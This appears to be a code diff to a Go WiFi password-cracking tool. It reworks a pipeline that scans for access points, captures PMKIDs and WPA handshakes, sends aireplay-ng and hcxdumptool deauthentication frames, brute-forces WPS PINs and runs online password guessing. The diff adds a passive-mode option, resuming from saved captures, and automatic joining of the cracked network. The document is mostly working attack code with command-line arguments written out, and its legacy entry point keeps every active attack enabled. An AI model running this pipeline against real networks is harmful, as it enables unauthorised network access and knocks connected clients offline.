@@ -91,6 +91,16 @@ type Result struct {
 	Elapsed     time.Duration `json:"elapsed"`
 }
 
+// Options controls active radio operations and post-recovery connection.
+// The zero value is passive and does not join the recovered network.
+type Options struct {
+	AllowActive bool
+	Connect     bool
+	// ResumeFile continues offline auditing from a preserved PMKID/handshake
+	// hash without repeating radio capture.
+	ResumeFile string
+}
+
 // ---------------------------------------------------------------------------
 // Capture directory
 // ---------------------------------------------------------------------------
@@ -505,10 +515,18 @@ func scanLinux(iface string, duration int) []WifiTarget {
 // PMKID capture
 // ---------------------------------------------------------------------------
 
-// CapturePMKID captures a PMKID from the target AP using hcxdumptool.
-//
-// PMKID is extracted from the AP's first EAPOL message during association.
-// Does NOT require any connected clients. Approximately 60% of APs are vulnerable.
+func pmkidCaptureArgs(iface, captureFile, filterlist string) []string {
+	return []string{
+		"-i", iface,
+		"-o", captureFile,
+		"--filterlist_ap=" + filterlist,
+		"--filtermode=2",
+		"--enable_status=1",
+	}
+}
+
+// CapturePMKID passively captures a PMKID from the target AP using hcxdumptool.
+// It does not enable active beacon or deauthentication operations.
 func CapturePMKID(target WifiTarget, iface string, timeout time.Duration) (*Result, error) {
 	start := time.Now()
 	result := &Result{Method: PMKID, Success: false}
@@ -554,11 +572,7 @@ func CapturePMKID(target WifiTarget, iface string, timeout time.Duration) (*Resu
 	cmd := exec.CommandContext(
 		context.Background(),
 		hcxdumptool,
-		"-i", iface,
-		"-o", captureFile,
-		"--filterlist_ap="+filterlist,
-		"--filtermode=2",
-		"--enable_status=1",
+		pmkidCaptureArgs(iface, captureFile, filterlist)...,
 	)
 
 	if err := cmd.Start(); err != nil {
@@ -619,11 +633,13 @@ func CapturePMKID(target WifiTarget, iface string, timeout time.Duration) (*Resu
 // Handshake capture
 // ---------------------------------------------------------------------------
 
-// CaptureHandshake captures a WPA 4-way handshake by deauthing a client.
-//
-// Requires at least one client connected to the target AP. Sends deauth
-// frames to disconnect a client, then captures the handshake on reconnect.
+// CaptureHandshake captures a WPA 4-way handshake using the legacy active
+// behavior. New callers should use RunCrackWithOptions for passive capture.
 func CaptureHandshake(target WifiTarget, iface string, timeout time.Duration) (*Result, error) {
+	return captureHandshakeWithOptions(target, iface, timeout, true)
+}
+
+func captureHandshakeWithOptions(target WifiTarget, iface string, timeout time.Duration, allowActive bool) (*Result, error) {
 	start := time.Now()
 	result := &Result{Method: Handshake, Success: false}
 
@@ -642,14 +658,14 @@ func CaptureHandshake(target WifiTarget, iface string, timeout time.Duration) (*
 		return result, nil
 	}
 
-	// Prefer hcxdumptool (handles deauth + capture in one tool).
-	hcxResult, hcxErr := captureHandshakeHcx(target, iface, outputDir, timeout, start)
+	// Prefer hcxdumptool for capture; active operations are explicitly gated.
+	hcxResult, hcxErr := captureHandshakeHcx(target, iface, outputDir, timeout, start, allowActive)
 	if hcxErr == nil {
 		return hcxResult, nil
 	}
 
-	// Fallback: airodump-ng + aireplay-ng.
-	airResult, airErr := captureHandshakeAircrack(target, iface, outputDir, timeout, start)
+	// Fallback: passive airodump-ng, with optional aireplay-ng deauthentication.
+	airResult, airErr := captureHandshakeAircrack(target, iface, outputDir, timeout, start, allowActive)
 	if airErr == nil {
 		return airResult, nil
 	}
@@ -659,8 +675,22 @@ func CaptureHandshake(target WifiTarget, iface string, timeout time.Duration) (*
 	return result, nil
 }
 
+func handshakeHcxArgs(iface, captureFile, filterlist string, allowActive bool) []string {
+	args := []string{
+		"-i", iface,
+		"-o", captureFile,
+		"--filterlist_ap=" + filterlist,
+		"--filtermode=2",
+		"--enable_status=1",
+	}
+	if allowActive {
+		args = append(args, "--active_beacon", "--deauthentication")
+	}
+	return args
+}
+
 // captureHandshakeHcx captures handshake using hcxdumptool.
-func captureHandshakeHcx(target WifiTarget, iface, outputDir string, timeout time.Duration, start time.Time) (*Result, error) {
+func captureHandshakeHcx(target WifiTarget, iface, outputDir string, timeout time.Duration, start time.Time, allowActive bool) (*Result, error) {
 	hcxdumptool, err := findHcxdumptool()
 	if err != nil {
 		return nil, err
@@ -683,13 +713,7 @@ func captureHandshakeHcx(target WifiTarget, iface, outputDir string, timeout tim
 	cmd := exec.CommandContext(
 		context.Background(),
 		hcxdumptool,
-		"-i", iface,
-		"-o", captureFile,
-		"--filterlist_ap="+filterlist,
-		"--filtermode=2",
-		"--enable_status=1",
-		"--active_beacon",
-		"--deauthentication",
+		handshakeHcxArgs(iface, captureFile, filterlist, allowActive)...,
 	)
 
 	if err := cmd.Start(); err != nil {
@@ -741,13 +765,10 @@ func captureHandshakeHcx(target WifiTarget, iface, outputDir string, timeout tim
 	return result, nil
 }
 
-// captureHandshakeAircrack captures handshake using airodump-ng + aireplay-ng.
-func captureHandshakeAircrack(target WifiTarget, iface, outputDir string, timeout time.Duration, start time.Time) (*Result, error) {
+// captureHandshakeAircrack captures handshake using airodump-ng. Deauthentication
+// through aireplay-ng is attempted only when active operations are allowed.
+func captureHandshakeAircrack(target WifiTarget, iface, outputDir string, timeout time.Duration, start time.Time, allowActive bool) (*Result, error) {
 	airodump, err := findAirodump()
-	if err != nil {
-		return nil, err
-	}
-	aireplay, err := findAireplay()
 	if err != nil {
 		return nil, err
 	}
@@ -770,26 +791,30 @@ func captureHandshakeAircrack(target WifiTarget, iface, outputDir string, timeou
 		return nil, fmt.Errorf("start airodump-ng: %w", err)
 	}
 
-	// Give airodump time to start capturing.
-	time.Sleep(3 * time.Second)
+	if allowActive {
+		aireplay, err := findAireplay()
+		if err == nil {
+			// Give airodump time to start before sending deauthentication.
+			time.Sleep(3 * time.Second)
 
-	// Send deauth to a client (or broadcast if none known).
-	deauthTarget := "FF:FF:FF:FF:FF:FF"
-	if len(target.Clients) > 0 {
-		deauthTarget = target.Clients[0]
+			deauthTarget := "FF:FF:FF:FF:FF:FF"
+			if len(target.Clients) > 0 {
+				deauthTarget = target.Clients[0]
+			}
+
+			ctx, cancel := context.WithTimeout(context.Background(), 15*time.Second)
+			deauthCmd := exec.CommandContext(
+				ctx,
+				aireplay,
+				"--deauth", "5",
+				"-a", target.BSSID,
+				"-c", deauthTarget,
+				iface,
+			)
+			_ = deauthCmd.Run()
+			cancel()
+		}
 	}
-
-	ctx, cancel := context.WithTimeout(context.Background(), 15*time.Second)
-	deauthCmd := exec.CommandContext(
-		ctx,
-		aireplay,
-		"--deauth", "5",
-		"-a", target.BSSID,
-		"-c", deauthTarget,
-		iface,
-	)
-	_ = deauthCmd.Run()
-	cancel()
 
 	// Wait for handshake.
 	remaining := timeout - time.Since(start)
@@ -2157,9 +2182,41 @@ func FindWordlists() []string {
 // Full cracking pipeline
 // ---------------------------------------------------------------------------
 
-// RunCrack runs the full cracking pipeline against a target.
-//
-// Pipeline (ordered by speed and effectiveness):
+type crackOperations struct {
+	scanTargets      func(string, int) ([]WifiTarget, error)
+	scanWPSTargets   func(string, time.Duration) []WifiTarget
+	capturePMKID     func(WifiTarget, string, time.Duration) (*Result, error)
+	captureHandshake func(WifiTarget, string, time.Duration, bool) (*Result, error)
+	crackWPSPixie    func(WifiTarget, string, time.Duration) (*Result, error)
+	crackWPSPin      func(WifiTarget, string, time.Duration) (*Result, error)
+	onlineBruteForce func(WifiTarget, string, time.Duration) (*Result, error)
+	joinWiFi         func(string, string, string) error
+}
+
+var defaultCrackOperations = crackOperations{
+	scanTargets:      ScanTargets,
+	scanWPSTargets:   ScanWPSTargets,
+	capturePMKID:     CapturePMKID,
+	captureHandshake: captureHandshakeWithOptions,
+	crackWPSPixie:    CrackWPSPixie,
+	crackWPSPin:      CrackWPSPin,
+	onlineBruteForce: OnlineBruteForce,
+	joinWiFi:         platform.JoinWiFi,
+}
+
+// RunCrack preserves the legacy active pipeline and never joins a network.
+func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Result, error) {
+	return RunCrackWithOptions(iface, targetSSID, wordlist, timeout, Options{AllowActive: true})
+}
+
+// RunCrackWithOptions runs the cracking pipeline. Passive mode skips WPS
+// scanning and attacks, online guessing, active beacons, and deauthentication.
+// Offline SmartCrack, dictionary, and mask attacks remain enabled.
+func RunCrackWithOptions(iface, targetSSID, wordlist string, timeout time.Duration, opts Options) ([]Result, error) {
+	return runCrackWithOptions(iface, targetSSID, wordlist, timeout, opts, defaultCrackOperations)
+}
+
+// RunCrack pipeline (ordered by speed and effectiveness):
 //  1. PMKID capture              -- client-less, ~60% of APs vulnerable
 //  2. WPS Pixie-Dust             -- fast (5-30s), ~30% of WPS-enabled APs
 //  3. SmartCrack PMKID (1-3)     -- common passwords + numeric patterns + word combos
@@ -2169,16 +2226,19 @@ func FindWordlists() []string {
 //  7. WPS PIN brute force         -- slow (2-10h)
 //  8. Smart brute force (stage 5) -- masks + rules for common patterns
 //  9. Online brute force          -- last resort, no monitor mode needed
-func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Result, error) {
+func runCrackWithOptions(iface, targetSSID, wordlist string, timeout time.Duration, opts Options, ops crackOperations) (results []Result, retErr error) {
 	if strings.TrimSpace(targetSSID) == "" {
 		return nil, fmt.Errorf("a target SSID is required")
 	}
-	var results []Result
+	var target *WifiTarget
+	defer func() {
+		finalizeCrackResults(results, target, iface, opts.Connect, ops.joinWiFi)
+	}()
 
 	// Step 1: Scan for targets.
 	log.Printf("[crack] Step 1: Scanning for WiFi targets...")
 	scanDuration := 10
-	targets, err := ScanTargets(iface, scanDuration)
+	targets, err := ops.scanTargets(iface, scanDuration)
 	if err != nil || len(targets) == 0 {
 		results = append(results, Result{
 			Method:  PMKID,
@@ -2189,7 +2249,6 @@ func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Resu
 	}
 
 	// Step 2: Select target.
-	var target *WifiTarget
 	if targetSSID != "" {
 		for i := range targets {
 			if strings.EqualFold(targets[i].SSID, targetSSID) {
@@ -2213,9 +2272,9 @@ func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Resu
 
 	log.Printf("[crack] Target: %s (%s) ch=%d signal=%ddBm", target.SSID, target.BSSID, target.Channel, target.Signal)
 
-	// Enrich target with WPS info if not already set.
-	if !target.WPSEnabled {
-		wpsTargets := ScanWPSTargets(iface, 10*time.Second)
+	// Enrich target with WPS info only when active operations are allowed.
+	if opts.AllowActive && !target.WPSEnabled {
+		wpsTargets := ops.scanWPSTargets(iface, 10*time.Second)
 		for _, wt := range wpsTargets {
 			if strings.EqualFold(wt.BSSID, target.BSSID) {
 				target.WPSEnabled = wt.WPSEnabled
@@ -2226,27 +2285,38 @@ func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Resu
 		}
 	}
 
-	// Collect hash files for SmartCrack stages later.
+	// Collect hash files for SmartCrack stages later. A resumed job starts
+	// with its preserved offline evidence and skips both capture stages.
 	var hashFiles []string
+	if opts.ResumeFile != "" {
+		if info, err := os.Stat(opts.ResumeFile); err != nil || info.Size() == 0 {
+			return nil, fmt.Errorf("resume capture is missing or empty")
+		}
+		hashFiles = append(hashFiles, opts.ResumeFile)
+		log.Printf("[crack] Resuming offline audit from preserved capture; no radio capture")
+	}
 
 	// Step 3: Try PMKID capture (client-less, most effective).
-	log.Printf("[crack] Step 3: PMKID capture...")
-	pmkidResult, _ := CapturePMKID(*target, iface, timeout)
-	if pmkidResult != nil {
-		results = append(results, *pmkidResult)
-		if pmkidResult.Success && pmkidResult.CaptureFile != "" {
-			hashFiles = append(hashFiles, pmkidResult.CaptureFile)
+	if opts.ResumeFile == "" {
+		log.Printf("[crack] Step 3: PMKID capture...")
+		pmkidResult, _ := ops.capturePMKID(*target, iface, timeout)
+		if pmkidResult != nil {
+			results = append(results, *pmkidResult)
+			saveResumeJob(*target, pmkidResult)
+			if pmkidResult.Success && pmkidResult.CaptureFile != "" {
+				hashFiles = append(hashFiles, pmkidResult.CaptureFile)
+			}
 		}
 	}
 
 	// Step 4: WPS Pixie-Dust (fast, try before slow hashcat).
-	if target.WPSEnabled && !target.WPSLocked {
+	if opts.AllowActive && target.WPSEnabled && !target.WPSLocked {
 		log.Printf("[crack] Step 4: WPS Pixie-Dust...")
 		pixieTimeout := timeout
 		if pixieTimeout > 5*time.Minute {
 			pixieTimeout = 5 * time.Minute
 		}
-		pixieResult, _ := CrackWPSPixie(*target, iface, pixieTimeout)
+		pixieResult, _ := ops.crackWPSPixie(*target, iface, pixieTimeout)
 		if pixieResult != nil {
 			results = append(results, *pixieResult)
 			if pixieResult.Success && pixieResult.Password != "" {
@@ -2272,24 +2342,27 @@ func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Resu
 	}
 
 	// Step 6: Try handshake capture (needs clients).
-	log.Printf("[crack] Step 6: Handshake capture...")
-	hsResult, _ := CaptureHandshake(*target, iface, timeout)
-	if hsResult != nil {
-		results = append(results, *hsResult)
-		if hsResult.Success && hsResult.CaptureFile != "" {
-			hashFiles = append(hashFiles, hsResult.CaptureFile)
+	if opts.ResumeFile == "" {
+		log.Printf("[crack] Step 6: Handshake capture...")
+		hsResult, _ := ops.captureHandshake(*target, iface, timeout, opts.AllowActive)
+		if hsResult != nil {
+			results = append(results, *hsResult)
+			saveResumeJob(*target, hsResult)
+			if hsResult.Success && hsResult.CaptureFile != "" {
+				hashFiles = append(hashFiles, hsResult.CaptureFile)
 
-			// Step 7: SmartCrack stages 1-3 on handshake hash.
-			log.Printf("[crack] Step 7: SmartCrack (stages 1-3) on handshake hash...")
-			smartTimeout := min(15*time.Minute, timeout)
-			smartResult, _ := smartCrackWithOptions(hsResult.CaptureFile, smartTimeout, smartCrackOptions{
-				startStage: smartCrackStageCommonPasswords,
-				endStage:   smartCrackStageWordNumberRules,
-			})
-			if smartResult != nil {
-				results = append(results, *smartResult)
-				if smartResult.Success {
-					return results, nil
+				// Step 7: SmartCrack stages 1-3 on handshake hash.
+				log.Printf("[crack] Step 7: SmartCrack (stages 1-3) on handshake hash...")
+				smartTimeout := min(15*time.Minute, timeout)
+				smartResult, _ := smartCrackWithOptions(hsResult.CaptureFile, smartTimeout, smartCrackOptions{
+					startStage: smartCrackStageCommonPasswords,
+					endStage:   smartCrackStageWordNumberRules,
+				})
+				if smartResult != nil {
+					results = append(results, *smartResult)
+					if smartResult.Success {
+						return results, nil
+					}
 				}
 			}
 		}
@@ -2318,13 +2391,13 @@ func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Resu
 	}
 
 	// Step 9: WPS PIN brute force (slow -- 2-10 hours).
-	if target.WPSEnabled && !target.WPSLocked {
+	if opts.AllowActive && target.WPSEnabled && !target.WPSLocked {
 		log.Printf("[crack] Step 9: WPS PIN brute force...")
 		pinTimeout := timeout * 4
 		if pinTimeout > time.Hour {
 			pinTimeout = time.Hour
 		}
-		pinResult, _ := CrackWPSPin(*target, iface, pinTimeout)
+		pinResult, _ := ops.crackWPSPin(*target, iface, pinTimeout)
 		if pinResult != nil {
 			results = append(results, *pinResult)
 			if pinResult.Success {
@@ -2351,15 +2424,51 @@ func RunCrack(iface, targetSSID, wordlist string, timeout time.Duration) ([]Resu
 		}
 	}
 
-	// Step 11: Online brute force (last resort, no monitor mode needed).
-	log.Printf("[crack] Step 11: Online brute force (last resort)...")
-	onlineTimeout := min(1*time.Hour, timeout)
-	onlineResult, _ := OnlineBruteForce(*target, iface, onlineTimeout)
-	if onlineResult != nil {
-		results = append(results, *onlineResult)
+	// Step 11: Online brute force (last resort, explicitly active only).
+	if opts.AllowActive {
+		log.Printf("[crack] Step 11: Online brute force (last resort)...")
+		onlineTimeout := min(1*time.Hour, timeout)
+		onlineResult, _ := ops.onlineBruteForce(*target, iface, onlineTimeout)
+		if onlineResult != nil {
+			results = append(results, *onlineResult)
+		}
 	}
 
 	return results, nil
+}
+
+func finalizeCrackResults(results []Result, target *WifiTarget, iface string, connect bool, joinWiFi func(string, string, string) error) {
+	password := ""
+	for i := range results {
+		if results[i].Password == "" {
+			continue
+		}
+		password = results[i].Password
+		// Result.Details is displayed and logged by callers. Keep credentials
+		// available in Result.Password without exposing them in those details.
+		results[i].Details = "Password recovered"
+	}
+	if password == "" || target == nil {
+		return
+	}
+
+	if connect {
+		if err := joinWiFi(iface, target.SSID, password); err != nil {
+			log.Printf("[crack] automatic connection to %q failed: %v", target.SSID, err)
+			for i := range results {
+				if results[i].Password != "" {
+					results[i].Details = "Password recovered; automatic connection failed"
+				}
+			}
+		} else {
+			log.Printf("[crack] connected to %q after password recovery", target.SSID)
+			for i := range results {
+				if results[i].Password != "" {
+					results[i].Details = "Password recovered; connected automatically"
+				}
+			}
+		}
+	}
 }
 
 // ---------------------------------------------------------------------------
